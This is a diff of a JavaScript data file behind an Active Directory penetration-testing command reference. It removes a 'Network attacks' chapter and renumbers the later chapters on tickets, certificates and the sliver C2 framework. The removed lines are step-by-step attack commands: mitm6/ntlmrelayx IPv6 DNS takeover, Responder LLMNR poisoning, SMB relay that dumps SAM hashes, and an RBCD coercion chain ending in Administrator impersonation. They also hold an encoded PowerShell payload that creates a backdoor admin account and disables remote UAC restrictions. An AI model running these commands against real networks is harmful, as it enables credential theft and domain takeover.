@@ -1,140 +1,6 @@
 usefullCommandList["ad_techniques"] = [
     {
-        chapter: "1. Network attacks",
-        chapter_commands: [
-            {
-                "title": "mitm6: IPv6 DNS takeover",
-                "explanation": "Utilize mitm6 with ntlmrelayx to perform an IPv6 DNS takeover attack in an Active Directory environment.",
-                "language": bash,
-                "command": "mitm6/ ntlmrelayx # IPv6 DNS takeover",
-                "command_variation": `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it won't work if the AD environment is not using IPv6
-
-##### REFERENCE:
-# https://github.com/dirkjanm/mitm6
-
-##### START EXPLOITATION
-
-# Step 1: run the following command on shell 1
-# This command relays captured NTLMv2 credentials over IPv6 to an LDAPS server (often the DC), pretending to be part of the domain testfakepad.{{DOMAIN}}.{{ROOTDNS}}, and stores any looted data in the 'loot' folder.
-ntlmrelayx.py -6 -t ldaps://{{RHOST}} -wh testfakepad.{{DOMAIN}}.{{ROOTDNS}} -l loot
-
-# Step 2. run the following command on shell 2
-mitm6 -d {{DOMAIN}}.{{ROOTDNS}}
-
-# Step 3. if both commands are running, reboot a workstation of the active directory domain, you will shortly after see a result
-...
-
-##### END EXPLOITATION`
-            },
-            {
-                "title": "LLMNR poisoning attack",
-                "explanation": "Use 'responder' to perform LLMNR poisoning in an Active Directory environment.",
-                "language": bash,
-                "command": "responder # LLMNR poisoning",
-                "command_variation": `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it won't work if LLMNR and NBT-NS is disabled in the network
-
-##### REFERENCE:
-# https://tcm-sec.com/llmnr-poisoning-and-how-to-prevent-it/
-
-##### START EXPLOITATION
-
-# Step 1: setup responder to capture the hashes (make sure SMB and HTTP are disabled in responder.conf)
-responder -I {{NIC}} -Pv
-
-# Step 2: generate traffic, by navigating to a share that does not exist from 1 of the workstations
-...
-
-##### END EXPLOITATION`
-            },
-            {
-                "title": "SMB-relay attack",
-                "explanation": "Use 'ntlmrelayx' with responder to perform SMB relay attacks in an Active Directory environment.",
-                "language": bash,
-                "command": "ntlmrelayx # SMB relay attack",
-                "command_variation": `##### REQUIREMENTS:
-# this can be ran if your machine is part of the internal AD network
-# it requires targets that have SMB signing disabled (or enabled but not required)
-# CANNOT BE RAN IF RESPONDER IS RUNNING SIMULTANEOUSLY WITH SMB ENABLED
-
-##### REFERENCE:
-# https://tcm-sec.com/smb-relay-attacks-and-how-to-prevent-them/
-
-##### START EXPLOITATION
-
-### ----- INIT RESPONDER ----- ###
-# 1. start responder for capturing NTLMv2 hashes (make sure SMB is DISABLED)
-responder -I {{NIC}} -Pv
-
-# NOW ALL NTLMv2 HASHES THAT ARE CAPTURED WILL BE RELAYED ONCE NTLMRELAYX IS STARTED
-
-### ----- INIT SMB-RELAY ----- ###
-# 1. scan the host to check if smb signing is disabled (or enabled but not required)
-nmap --script=smb2-security-mode.nse -p445 {{RHOST}}
-
-# 2. create a targets.txt file with hosts that have smb signing disabled (or enabled but not required) - one ip-address per line
-...
-
-# 3. setup ntlmrelayx.py to relay the captured hashes to the targets and execute a command
-sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server # this will dump the SAM hashes
-
-##### ALTERNATIVES
-# A. add a the account 'tempUserG:DiffPword951' to the system, then add tempUserG account to the local admin group && disable remote UAC restrictions (privileged admin)
-sudo ntlmrelayx.py -tf targets.txt -smb2support --no-http-server -c "powershell -enc bgBlAHQAIAB1AHMAZQByACAAIgB0AGUAbQBwAFUAcwBlAHIARwAiACAAIgBEAGkAZgBmAFAAdwBvAHIAZAA5ADUAMQAiACAALwBhAGQAZAAgADsAIABuAGUAdAAgAGwAbwBjAGEAbABnAHIAbwB1AHAAIABBAGQAbQBpAG4AaQBzAHQAcgBhAHQAbwByAHMAIAAiAHQAZQBtAHAAVQBzAGUAcgBHACIAIAAvAGEAZABkACAAOwAgAHIAZQBnACAAYQBkAGQAIAAiAEgASwBMAE0AXABTAE8ARgBUAFcAQQBSAEUAXABNAGkAYwByAG8AcwBvAGYAdABcAFcAaQBuAGQAbwB3AHMAXABDAHUAcgByAGUAbgB0AFYAZQByAHMAaQBvAG4AXABQAG8AbABpAGMAaQBlAHMAXABTAHkAcwB0AGUAbQAiACAALwB2ACAATABvAGMAYQBsAEEAYwBjAG8AdQBuAHQAVABvAGsAZQBuAEYAaQBsAHQAZQByAFAAbwBsAGkAYwB5ACAALwB0ACAAUgBFAEcAXwBEAFcATwBSAEQAIAAvAGQAIAAxACAALwBmAA=="
-
-##### END EXPLOITATION`
-            },
-            {
-                title: "ntlmrelayx # SMB relay attack (with coerce/ coercion)",
-                explanation: "Use 'ntlmrelayx' with nxc coerce_plus module to perform SMB relay attacks in an Active Directory environment.",
-                language: bash,
-                command: "ntlmrelayx # SMB relay attack (with coerce/ coercion)",
-                command_variation: `##### DESCRIPTION
-# In order to perform an SMB relay attack with coercion, you can use ntlmrelayx with the coerce_plus module of nxc. This will allow you to coerce a target machine to authenticate to you, which will then add a computer account to the domain, add delegation rights to that account and allow it to impersonate users on the target system via S4U2Proxy.
-
-##### REQUIREMENTS:
-# - LDAP signing and channel binding must be disabled/not enforced on the DC
-# - Machine Account Quota (MAQ) > 0 to create a new computer account (default: 10)
-# - LDAPS must be available on the DC (computer account creation requires encryption)
-# - You can only configure RBCD on the machine whose authentication you relay (SELF write access)
-# - The user to impersonate must not be in Protected Users or have the "sensitive and cannot be delegated" flag
-
-##### REFERENCE:
-# https://labs.jumpsec.com/ntlm-relaying-making-the-old-new-again/ - # LDAP Signing - RBCD
-
-##### START EXPLOITATION
-# 1. Check if ldap signing is disabled on the target (DC) and if MAQ > 0
-nxc ldap {{DOMAIN}}.{{ROOTDNS}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M maq
-
-# 2. setup impacket-ntlmrelayx
-impacket-ntlmrelayx -t ldaps://{{DOMAIN}}.{{ROOTDNS}} --delegate-access --remove-mic -smb2support
-
-# 3. Coerce target machine to authenticate to us (separate terminal), this will add a computer account to the domain, add delegation rights to that account and allow it to impersonate users on the target system via S4U2Proxy
-nxc smb {{TARGET_HOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -d '{{DOMAIN}}'.'{{ROOTDNS}}' -M coerce_plus -o LISTENER={{LHOST}}
-
-# Expected output from ntlmrelayx:
-# [*] (SMB): Authenticating against ldaps://{{DOMAIN}}.{{ROOTDNS}} SUCCEED
-# [*] Adding new computer with username: XXXXXXXX$ and password: YYYYYYYY result: OK
-# [*] Delegation rights modified succesfully!
-# [*] XXXXXXXX$ can now impersonate users on {{TARGET_NAME}}$ via S4U2Proxy
-
-# 4. Note the created computer account and password from output, then request A service ticket
-impacket-getST -spn 'cifs/{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}' -impersonate "Administrator" '{{DOMAIN}}'/'{{NEW_COMPUTER}}$':'{{NEW_PASSWORD}}' -dc-ip {{RHOST}}
-
-# once the kerberos ticket is retrieved, you can impersonate the administrator user on the target system (for example:)
-export KRB5CCNAME=Administrator@{{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}@{{DOMAIN}}.{{ROOTDNS}}.ccache
-nxc smb {{target_hostname}} --use-kcache
-psexec.py -k {{target_hostname}}.{{DOMAIN}}.{{ROOTDNS}}
-
-##### END EXPLOITATION`
-            }
-        ]
-    },
-    {
-        chapter: "2. Permission attacks",
+        chapter: "1. Permission attacks",
         chapter_commands: [
             {
                 "title": "Resource-based Constrained Delegation (RBCD) impacket",
@@ -225,7 +91,7 @@ getnthash.py -key <aes-hash> {{DOMAIN}}.{{ROOTDNS}}/<targetAccount>
         ]
     },
     {
-        chapter: "3. Ticket attacks",
+        chapter: "2. Ticket attacks",
         chapter_commands: [
             {
                 "title": "generate TGT ticket with Rubeus",
@@ -489,7 +355,7 @@ smbclient.py -k -no-pass '{{HOSTNAME}}'.'{{DOMAIN}}'.'{{ROOTDNS}}'
         ]
     },
     {
-        chapter: "4. Certificate attacks",
+        chapter: "3. Certificate attacks",
         chapter_commands: [
             {
                 "title": "Ticket attacks (certipy)",
@@ -651,7 +517,7 @@ evil-winrm -i {{HOSTNAME}}.{{DOMAIN}}.{{ROOTDNS}} -u tempUserG -p DiffPword951
         ]
     },
     {
-        chapter: "5. Miscellaneous attacks",
+        chapter: "4. Miscellaneous attacks",
         chapter_commands: [
             {
                 "title": "Read .vhd/ .vhdx SAM hashes",
@@ -945,7 +811,7 @@ impacket-getST -spn 'HTTP/WEB01.pirate.htb' -impersonate "administrator" 'pirate
         ]
     },
     {
-        chapter: "6. C2 framework: sliver",
+        chapter: "5. C2 framework: sliver",
         chapter_commands: [
             {
                 "title": "sliver C2 - initialize / startup",
